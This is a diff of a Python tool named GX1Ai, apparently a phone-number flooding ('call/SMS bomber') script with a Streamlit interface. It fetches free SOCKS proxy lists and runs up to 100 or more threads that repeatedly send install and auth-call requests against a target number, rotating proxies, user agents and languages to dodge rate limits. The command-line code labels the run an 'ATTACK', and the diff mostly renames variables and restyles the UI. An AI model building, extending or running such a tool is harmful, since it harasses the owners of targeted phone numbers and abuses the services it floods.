@@ -40,7 +40,7 @@ def generate_unique_ids():
 
 def fetch_internal_proxies():
   internal_proxies = []
-  sources = [
+  urls = [
       (
           "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=socks4&timeout=10000&country=all",
           "socks4://",
@@ -70,25 +70,27 @@ def fetch_internal_proxies():
           "socks4://",
       ),
   ]
-  for url, prefix in sources:
+  for url, prefix in urls:
     try:
-      response = requests.get(url, timeout=6)
+      response = requests.get(url, timeout=4)
       if response.status_code == 200:
-        for line in response.text.splitlines():
-          clean = line.strip()
-          if clean:
-            if "://" in clean:
-              internal_proxies.append(clean)
+        lines = response.text.splitlines()
+        for line in lines:
+          p = line.strip()
+          if p:
+            if "://" in p:
+              internal_proxies.append(p)
             else:
-              internal_proxies.append(f"{prefix}{clean}")
+              internal_proxies.append(f"{prefix}{p}")
     except:
       continue
   return list(set(internal_proxies))
 
 
 def load_proxies(filename="gx1gx1.txt"):
-  # سحب تلقائي بالكامل بدون الاعتماد على أي ملف
-  return fetch_internal_proxies()
+  # سحب داخلي تلقائي بالكامل بدون أي ملف
+  proxies = fetch_internal_proxies()
+  return list(set(proxies))
 
 
 def get_random_proxy(proxies):
@@ -100,9 +102,8 @@ def get_random_proxy(proxies):
 
 def get_proxy_info(proxy):
   if not proxy:
-    return "Direct Shadow Link"
-  addr = proxy.get("http", "Proxy Node")
-  return f"NODE // {addr}"
+    return "Direct Core"
+  return proxy.get("http", "Internal Proxy")
 
 
 def send_install_request(url, headers, payload, proxy=None, session=None):
@@ -139,9 +140,9 @@ def get_country_code():
 stats = {
     "ok": 0,
     "error": 0,
-    "last_ip": "SHADOW-AUTO",
-    "last_target": "-",
-    "pool_size": 0,
+    "proxies_count": 0,
+    "last_ip": "Internal Auto",
+    "last_phone": "-",
 }
 stats_lock = threading.Lock()
 
@@ -489,7 +490,7 @@ def worker_task(
     random_lang = random.choice(foreign_langs)
     proxy = get_random_proxy(proxies_list)
 
-    proxy_info = get_proxy_info(proxy) if proxy else "Direct Shadow Link"
+    proxy_info = get_proxy_info(proxy) if proxy else "Direct Core"
 
     headers = {
         "User-Agent": random.choice(user_agents),
@@ -508,8 +509,8 @@ def worker_task(
         "uuid": str(foxer),
     })
 
-    ok_inc = 0
-    err_inc = 0
+    ok_add = 0
+    err_add = 0
     try:
       if send_install_request(
           install_url, headers, payload_install, proxy, session
@@ -529,19 +530,19 @@ def worker_task(
         if send_auth_call_request(
             auth_call_url, headers, payload_auth_call, proxy, session
         ):
-          ok_inc = 1
+          ok_add = 1
         else:
-          err_inc = 1
+          err_add = 1
       else:
-        err_inc = 1
+        err_add = 1
     except:
-      err_inc = 1
+      err_add = 1
 
     with stats_lock:
-      stats["ok"] += ok_inc
-      stats["error"] += err_inc
+      stats["ok"] += ok_add
+      stats["error"] += err_add
       stats["last_ip"] = proxy_info
-      stats["last_target"] = f"{country_code}{target_number}"
+      stats["last_phone"] = f"{country_code}{target_number}"
 
     print(
         f"\r{colored('[+]', 'green')} Success: {stats['ok']} |"
@@ -914,91 +915,74 @@ foreign_langs = [
 ]
 
 
+@st.cache_resource
+def get_shared_stop_event():
+  return threading.Event()
+
+
 def run_streamlit_app():
   st.set_page_config(
-      page_title="GX1Ai // DARK ENGINE", page_icon="🩸", layout="centered"
+      page_title="GX1Ai // ABYSS CORE", page_icon="🩸", layout="centered"
   )
 
   st.markdown(
       """
         <style>
-        #MainMenu {visibility: hidden;}
-        footer {visibility: hidden;}
-        header {visibility: hidden;}
-        [data-testid="stToolbar"] {display: none !important;}
-        [data-testid="stDecoration"] {display: none !important;}
-        .viewerBadge_container__r5tak {display: none !important;}
-        .stAppDeployButton {display: none !important;}
-
+        #MainMenu, footer, header, [data-testid="stToolbar"], [data-testid="stDecoration"], .stAppDeployButton, .viewerBadge_container__r5tak {
+            display: none !important;
+            visibility: hidden !important;
+        }
         .stApp {
-            background: radial-gradient(circle at top, #1f0509 0%, #09090d 55%, #040406 100%);
-            color: #f3f4f6;
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: radial-gradient(circle at 50% 0%, #2a040b 0%, #09090d 55%, #030305 100%);
+            color: #f8fafc;
         }
-
-        .gx-skull-banner {
-            background: linear-gradient(135deg, rgba(127, 29, 29, 0.35), rgba(15, 15, 22, 0.92));
-            border: 1px solid rgba(239, 68, 68, 0.55);
-            box-shadow: 0 0 28px rgba(220, 38, 38, 0.25), inset 0 0 18px rgba(220, 38, 38, 0.12);
+        .abyss-header {
+            background: linear-gradient(145deg, rgba(120, 12, 32, 0.45), rgba(10, 10, 16, 0.96));
+            border: 1px solid rgba(255, 28, 68, 0.6);
+            box-shadow: 0 0 32px rgba(225, 29, 72, 0.35), inset 0 0 20px rgba(225, 29, 72, 0.15);
             border-radius: 16px;
-            padding: 20px 18px;
+            padding: 20px 16px;
             text-align: center;
-            margin-bottom: 18px;
+            margin-bottom: 16px;
         }
-
-        .gx-skull-title {
-            font-size: 30px;
+        .abyss-title {
+            font-size: 28px;
             font-weight: 900;
             letter-spacing: 3px;
-            color: #ff2e4c;
-            text-shadow: 0 0 14px rgba(255, 46, 76, 0.75);
+            color: #ff1e42;
+            text-shadow: 0 0 16px rgba(255, 30, 66, 0.85);
             margin: 0;
         }
-
-        .gx-skull-sub {
-            font-size: 13px;
-            color: #fca5a5;
-            letter-spacing: 1.5px;
+        .abyss-sub {
+            font-size: 12px;
+            color: #fda4af;
+            letter-spacing: 2px;
             margin-top: 6px;
         }
-
-        .gx-panel {
-            background: rgba(15, 16, 24, 0.88);
-            border: 1px solid rgba(255, 46, 76, 0.28);
+        .abyss-box {
+            background: rgba(14, 15, 23, 0.92);
+            border: 1px solid rgba(255, 30, 66, 0.35);
+            box-shadow: 0 0 24px rgba(0, 0, 0, 0.75), 0 0 14px rgba(225, 29, 72, 0.16);
             border-radius: 14px;
-            padding: 14px;
-            margin-bottom: 12px;
-            box-shadow: 0 8px 24px rgba(0, 0, 0, 0.55);
-        }
-
-        .gx-telemetry {
-            background: linear-gradient(90deg, rgba(24, 9, 14, 0.95), rgba(12, 14, 24, 0.95));
-            border-left: 4px solid #ff2e4c;
-            border-right: 4px solid #e11d48;
-            border-radius: 12px;
             padding: 14px;
             font-family: monospace;
             font-size: 14px;
-            color: #fecdd3;
-            box-shadow: 0 0 22px rgba(225, 29, 72, 0.22);
+            color: #ffe4e6;
+            margin-top: 12px;
         }
-
         div.stButton > button {
             width: 100%;
             border-radius: 10px;
             font-weight: 800;
-            letter-spacing: 1px;
             padding: 10px 14px;
-            border: 1px solid rgba(255, 46, 76, 0.5);
-            background: linear-gradient(135deg, #991b1b, #450a0a);
+            background: linear-gradient(135deg, #9f1239, #4c0519);
             color: #ffffff;
-            transition: all 0.2s ease;
+            border: 1px solid rgba(255, 46, 76, 0.65);
+            box-shadow: 0 0 14px rgba(225, 29, 72, 0.25);
         }
-
         div.stButton > button:hover {
+            box-shadow: 0 0 22px rgba(255, 46, 76, 0.7);
             border-color: #ff4d6d;
-            box-shadow: 0 0 18px rgba(255, 46, 76, 0.55);
-            transform: translateY(-1px);
         }
         </style>
         """,
@@ -1007,20 +991,16 @@ def run_streamlit_app():
 
   st.markdown(
       """
-        <div class="gx-skull-banner">
-            <p class="gx-skull-title">☠️ GX1Ai // SHADOW CORE ☠️</p>
-            <div class="gx-skull-sub">AUTO-PROXY ENGINE • ZERO FILE MODE • علــش</div>
+        <div class="abyss-header">
+            <p class="abyss-title">☠️ GX1Ai // ABYSS ENGINE ☠️</p>
+            <div class="abyss-sub">INTERNAL AUTO-PROXY • FULL SPEED • علــش</div>
         </div>
         """,
       unsafe_allow_html=True,
   )
 
-  if "stop_event" not in st.session_state:
-    st.session_state.stop_event = threading.Event()
-  if "running" not in st.session_state:
-    st.session_state.running = False
+  stop_event = get_shared_stop_event()
 
-  st.markdown('<div class="gx-panel">', unsafe_allow_html=True)
   mode_label = st.selectbox(
       "🎯 Target Mode",
       [
@@ -1043,29 +1023,32 @@ def run_streamlit_app():
     country_code = "+972"
     number = "RANDOM"
 
-  workers_count = st.slider(
-      "⚡ Turbo Threads", min_value=1, max_value=120, value=90
-  )
-  st.markdown("</div>", unsafe_allow_html=True)
+  threads_count = st.slider("⚡ Threads", min_value=1, max_value=120, value=100)
 
   col1, col2 = st.columns(2)
-  start_btn = col1.button("🔥 IGNITE", disabled=st.session_state.running)
-  stop_btn = col2.button("🛑 TERMINATE", disabled=not st.session_state.running)
+  start_clicked = col1.button("🔥 START")
+  stop_clicked = col2.button("🛑 STOP")
 
-  if start_btn:
+  if stop_clicked:
+    stop_event.set()
+
+  if start_clicked:
+    stop_event.set()
+    time.sleep(0.1)
+    stop_event.clear()
+
     proxies_list = load_proxies()
     with stats_lock:
       stats["ok"] = 0
       stats["error"] = 0
-      stats["last_ip"] = "AUTO-POOL READY"
-      stats["pool_size"] = len(proxies_list)
-    st.session_state.stop_event.clear()
-    st.session_state.running = True
+      stats["proxies_count"] = len(proxies_list)
+      stats["last_ip"] = "Internal Pool Active"
+      stats["last_phone"] = f"{country_code}{number}"
 
-    def launch_pool():
-      with ThreadPoolExecutor(max_workers=workers_count) as executor:
-        for _ in range(workers_count):
-          if st.session_state.stop_event.is_set():
+    def run_pool():
+      with ThreadPoolExecutor(max_workers=threads_count) as executor:
+        for _ in range(threads_count):
+          if stop_event.is_set():
             break
           executor.submit(
               worker_task,
@@ -1074,50 +1057,31 @@ def run_streamlit_app():
               proxies_list,
               foreign_langs,
               choice,
-              st.session_state.stop_event,
+              stop_event,
           )
-      st.session_state.running = False
 
-    threading.Thread(target=launch_pool, daemon=True).start()
-
-  if stop_btn:
-    st.session_state.stop_event.set()
-    st.session_state.running = False
-
-  status_box = st.empty()
-  while st.session_state.running:
-    with stats_lock:
-      ok_val = stats["ok"]
-      err_val = stats["error"]
-      ip_val = stats["last_ip"]
-      tgt_val = stats["last_target"]
-      pool_val = stats["pool_size"]
-    status_box.markdown(
-        f"""
-            <div class="gx-telemetry">
-                <div>✅ <b>Success:</b> {ok_val} &nbsp;|&nbsp; ❌ <b>Failed:</b> {err_val} &nbsp;|&nbsp; 🌐 <b>Auto-Proxies:</b> {pool_val}</div>
-                <div style="margin-top:6px;">🎯 <b>Target:</b> {tgt_val} &nbsp;|&nbsp; ⚡ <b>Route:</b> {ip_val}</div>
-            </div>
-            """,
-        unsafe_allow_html=True,
-    )
-    time.sleep(0.4)
+    threading.Thread(target=run_pool, daemon=True).start()
 
   with stats_lock:
-    ok_val = stats["ok"]
-    err_val = stats["error"]
-    ip_val = stats["last_ip"]
-    tgt_val = stats["last_target"]
-    pool_val = stats["pool_size"]
-  status_box.markdown(
+    ok_now = stats["ok"]
+    err_now = stats["error"]
+    p_cnt = stats["proxies_count"]
+    l_ip = stats["last_ip"]
+    l_ph = stats["last_phone"]
+
+  st.markdown(
       f"""
-        <div class="gx-telemetry">
-            <div>✅ <b>Success:</b> {ok_val} &nbsp;|&nbsp; ❌ <b>Failed:</b> {err_val} &nbsp;|&nbsp; 🌐 <b>Auto-Proxies:</b> {pool_val}</div>
-            <div style="margin-top:6px;">🎯 <b>Target:</b> {tgt_val} &nbsp;|&nbsp; ⚡ <b>Route:</b> {ip_val}</div>
+        <div class="abyss-box">
+            <div>✅ <b>Success:</b> {ok_now} &nbsp;|&nbsp; ❌ <b>Failed:</b> {err_now} &nbsp;|&nbsp; 🌐 <b>Internal Proxies:</b> {p_cnt}</div>
+            <div style="margin-top:6px;">📱 <b>Target:</b> {l_ph} &nbsp;|&nbsp; ⚡ <b>Node:</b> {l_ip}</div>
         </div>
         """,
       unsafe_allow_html=True,
   )
+
+  if not stop_event.is_set() and (ok_now > 0 or err_now > 0 or p_cnt > 0):
+    time.sleep(1)
+    st.rerun()
 
 
 def is_running_under_streamlit():
@@ -1137,7 +1101,7 @@ if __name__ == "__main__":
     ascii_art = pyfiglet.figlet_format("GX1Ai", font="slant")
     print(colored(ascii_art, "red", attrs=["bold"]))
 
-    print(colored("☠️ SHADOW ENGINE // AUTO-PROXY MODE", "red", attrs=["bold"]))
+    print(colored("★", "yellow"))
     print("1. Manual Input (Custom Number)")
     print("2. USA Random Numbers (+1)")
     print("3. Israel Random Numbers (+972)")
@@ -1160,12 +1124,14 @@ if __name__ == "__main__":
     proxies_list = load_proxies()
     print(
         colored(
-            f"\n[*] AUTO-FETCHED {len(proxies_list)} PROXIES. INITIALIZING...",
+            f"\n[*] INITIALIZING ATTACK ({len(proxies_list)} internal"
+            " proxies)...",
             "yellow",
         )
     )
-    cli_stop_event = threading.Event()
+    cli_stop = threading.Event()
 
+    # السرعة: تم رفعها إلى 60 خيط معالجة
     with ThreadPoolExecutor(max_workers=100) as executor:
       for _ in range(100):
         executor.submit(
@@ -1175,5 +1141,5 @@ if __name__ == "__main__":
             proxies_list,
             foreign_langs,
             choice,
-            cli_stop_event,
+            cli_stop,
         )
